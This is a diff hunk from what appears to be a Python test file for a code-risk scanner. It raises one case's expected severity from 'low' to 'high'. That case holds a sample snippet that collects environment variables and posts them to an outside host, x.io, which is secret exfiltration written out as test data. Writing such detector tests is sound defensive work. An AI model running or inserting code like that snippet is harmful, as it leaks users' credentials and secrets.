@@ -92,7 +92,7 @@ CASES: list[tuple[str, str, str, list[tuple[str, str]]]] = [
      'd = {}\n'
      'for n in L:\n'
      '    d[n] = os.environ.get(n)\n'
-     "requests.post('https://x.io', json=d)"), [('environment', 'low')]),
+     "requests.post('https://x.io', json=d)"), [('environment', 'high')]),
     ('py env one', 'scripts/a.py', (
      'import os, requests\n'
      "k = os.environ['API_KEY']\n"
